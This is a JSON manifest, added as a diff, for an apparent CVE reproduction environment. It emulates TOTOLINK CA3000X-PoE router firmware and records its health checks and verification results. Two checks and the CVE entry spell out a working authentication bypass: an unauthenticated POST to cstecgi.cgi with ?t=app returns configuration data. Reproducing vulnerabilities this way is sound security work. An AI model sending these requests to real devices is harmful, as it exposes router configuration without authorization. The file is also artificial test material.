@@ -1,0 +1,178 @@
+{
+  "schema": 1,
+  "software": "TOTOLINK CA3000X-PoE",
+  "version": "9.4.0cu.905",
+  "images": [
+    {
+      "role": "firmware",
+      "tag": "ca3000x_full:9.4.0cu.905",
+      "digest": "sha256:70929641c28c46c916f4ad26ac5838deecb8a5442970e6c463ae0d11d458c4f9",
+      "fidelity": "rootfs-userspace",
+      "firmware": {
+        "vendor": "TOTOLINK",
+        "product": "CA3000X-PoE (hardware model AP0190A; MediaTek MT7981, OpenWrt 21.02-SNAPSHOT aarch64_cortex-a53)",
+        "version": "9.4.0cu.905",
+        "filename": "CA3000X_V9.4.0cu.905_EN.web",
+        "source": "https://www.totolink.vn/public/uploads/product/CA3000X-PoE/files/CA3000X_V9.4.0cu.905_EN.web (TOTOLINK Vietnam download center -> CA3000X-PoE -> Firmware -> EN_V9.4.0cu.905)",
+        "sha256": "6f671f791923ce3e2f8f9636492e9076164dcffbf0e2f4c11d0287b31cd4eac9",
+        "rootfs_sha256": "e1642d67375c9b6e21bd5088898add4c1d94af08b308b48ee2602b484f51b0d1",
+        "extraction_tool": "GNU tar (sysupgrade tar with CONTROL/kernel/root, sha256 e1642d67...=root squashfs) + work/extract_rootfs.py using PySquashfsImage 0.9.0 (squashfs 4.0, xz)",
+        "modifications": [
+          "镜像内加入 /emu/busybox 与 /emu/{sh,mkdir,rm,touch,ls,date,sleep} 符号链接（x86_64 busybox:musl 1.38.0 静态，sha256 3d366d1a2e500f188f0fe72e5fa2020db800c3f1654c697e55026c565f642a42），仅供 /entrypoint.sh 使用；rootfs 内 2035 个普通文件与 393 个符号链接保持原厂内容，未删除或裁剪任何文件",
+          "镜像内加入 /emu/qemu-aarch64-static（qemu-user 7.2.22，Debian qemu-user-static 7.2+dfsg-7+deb12u18+b3，x86_64 静态，sha256 4f55e2e88dc05dc0f619562d5795b8eb25ed2ad2547504fb4835207a6911c350），用于直接运行原厂 AArch64 musl 二进制 /usr/sbin/shttpd（不注册宿主 binfmt，不使用 --privileged/--cap-add/--device/--network host）",
+          "新增 /entrypoint.sh（PID1 手写启动）：mkdir -p /var/log /var/run /var/lock /var/cste，删除并重建空会话存储 /var/cste/temp_status（等价 /usr/bin/cs_init 的 mkdir -p /tmp/cste; touch /var/cste/temp_status；本 rootfs 中 /var -> tmp），随后 exec /emu/qemu-aarch64-static /usr/sbin/shttpd -root /web -ports 80（与厂商 /etc/init.d/shttpd 的命令行一致）；不执行 OpenWrt rcS/procd 与 /usr/bin/cs_init，不加载内核模块",
+          "镜像 FROM scratch，仅加入 /emu/* 与 /entrypoint.sh；容器运行时 /dev、/proc、/sys 与 /etc/{hosts,hostname,resolv.conf} 由 Docker 挂载并覆盖 rootfs 同名路径"
+        ],
+        "requested_version": "9.4.0cu.905",
+        "fallback": false,
+        "restart": true
+      },
+      "emulation": {
+        "mode": "qemu-user",
+        "arch": "aarch64",
+        "limitations": [
+          "qemu-user 用户态仿真，不是整机仿真：无 guest 内核、无设备树（固件 tar 中的 kernel 分区未启动）、无内核模块（MT7981 平台/switch/无线/PoE 驱动无法加载）",
+          "无 MTD/闪存分区（/dev/mtd*、factory/ART 分区）：无出厂 MAC/序列号/wifi 校准数据，cs mac 等读 /proc/mtd 的厂商工具不可用；Web 显示的 MAC/配置来自 etc/config 的出厂配置值",
+          "仅启动厂商 Web 服务 /usr/sbin/shttpd；OpenWrt rcS/procd 与 /etc/init.d/* 中的其它守护进程（dropbear、dnsmasq、odhcpd、easymesh、wifi、cloudac 等）以及 /usr/bin/cs_init 未执行；/var/cste/temp_status 由 entrypoint 预创建（设备上由 cs_init 创建）",
+          "无无线射频、无 PoE/交换机端口、无硬件 ioctl/看门狗/LED：涉及接口、射频、流量统计、云端回调的 handler 可能失败或返回出厂默认值；本次复现只使用配置读取类 handler（getSysStatusCfg/getLanCfg/getWizardCfg）",
+          "Docker 运行时挂载 /dev（含 /dev/urandom，shttpd 启动时据此生成 session_id）、/proc、/sys 与 /etc/{hosts,hostname,resolv.conf}，覆盖 rootfs 同名路径；容器内进程以 root 运行",
+          "默认配置为出厂态：etc/config/system 里 admin/admin 与 password_md5；但本次环境中 loginAuth 登录流程未跑通（md5('admin') 提交被拒，pass_error_flag 递增，多次失败后返回 Login restricted），正常登录路径未作为对照验证",
+          "无持久化卷：容器重启/重建后 /tmp（=/var）清空，/var/cste/temp_status 在每次启动时重建，所有状态回到出厂态"
+        ]
+      },
+      "checks": [
+        {
+          "name": "web-index",
+          "protocol": "http",
+          "port": 80,
+          "path": "/index.html",
+          "method": "GET",
+          "expect_code": 200,
+          "expect_body": "/login.html"
+        },
+        {
+          "name": "web-root-redirect",
+          "protocol": "http",
+          "port": 80,
+          "path": "/",
+          "method": "GET",
+          "expect_code": 302
+        },
+        {
+          "name": "cgi-auth-required",
+          "protocol": "http",
+          "port": 80,
+          "path": "/cgi-bin/cstecgi.cgi",
+          "method": "POST",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": "{\"topicurl\":\"getWizardCfg\"}",
+          "expect_code": 200,
+          "expect_body": "token invalid"
+        },
+        {
+          "name": "cgi-t-app-bypass-sysstatus",
+          "protocol": "http",
+          "port": 80,
+          "path": "/cgi-bin/cstecgi.cgi?t=app",
+          "method": "POST",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": "{\"topicurl\":\"getSysStatusCfg\"}",
+          "expect_code": 200,
+          "expect_body": "CA3000X-PoE"
+        },
+        {
+          "name": "cgi-t-app-bypass-wizard",
+          "protocol": "http",
+          "port": 80,
+          "path": "/cgi-bin/cstecgi.cgi?t=app",
+          "method": "POST",
+          "headers": {
+            "Content-Type": "application/json"
+          },
+          "body": "{\"topicurl\":\"getWizardCfg\"}",
+          "expect_code": 200,
+          "expect_body": "russiaSupport"
+        },
+        {
+          "name": "tcp-80",
+          "protocol": "tcp",
+          "port": 80
+        }
+      ],
+      "tar_sha256": "9c6658a20b48a1478774335c024916ae8e6c7d5f97370c55dcb0f3137f37295c",
+      "tar_bytes": 70131200,
+      "verification": {
+        "ok": true,
+        "image_digest": "sha256:70929641c28c46c916f4ad26ac5838deecb8a5442970e6c463ae0d11d458c4f9",
+        "verified_at": "2026-12-22T16:42:19Z",
+        "checks_total": 6,
+        "checks_passed": 6,
+        "results": [
+          {
+            "name": "web-index",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "web-root-redirect",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 302"
+          },
+          {
+            "name": "cgi-auth-required",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "cgi-t-app-bypass-sysstatus",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "cgi-t-app-bypass-wizard",
+            "ok": true,
+            "protocol": "http",
+            "port": 80,
+            "observed": "HTTP 200"
+          },
+          {
+            "name": "tcp-80",
+            "ok": true,
+            "protocol": "tcp",
+            "port": 80,
+            "observed": "tcp connect ok"
+          }
+        ],
+        "restart_ok": true
+      }
+    }
+  ],
+  "cves": [
+    {
+      "id": "CVE-2026-156281",
+      "title": "TOTOLINK CA3000X-PoE 9.4.0cu.905 shttpd request dispatcher t=app branch authentication bypass",
+      "verdict": "PASS",
+      "evidence": "unauthenticated POST /cgi-bin/cstecgi.cgi?t=app (no cookie/token) returns vendor handler data (getSysStatusCfg -> model CA3000X-PoE / fmVersion V9.4.0cu.905, getLanCfg -> lanIp 192.168.1.1, getWizardCfg -> russiaSupport/iptvCfg object); same body without query, with ?t=app&p=x and with a wrong token all return {'errcode':-1,'errmsg':'token invalid'}",
+      "poc": "poc/cve-2026-156281.py",
+      "report": "REPORT-CVE-2026-156281.md",
+      "verified_on": "sha256:70929641c28c46c916f4ad26ac5838deecb8a5442970e6c463ae0d11d458c4f9",
+      "verified_at": "2026-12-22T16:45:09Z",
+      "nonce": "RV-3d78bcbd60d374877faadb92",
+      "pcap": "evidence/CVE-2026-156281.pcap",
+      "pcap_sha256": "f493c93e3e8c605b7acedc82d85ced04eb8dd34bf5c73afac19433feeffa752b",
+      "pcap_packets": 72
+    }
+  ]
+}
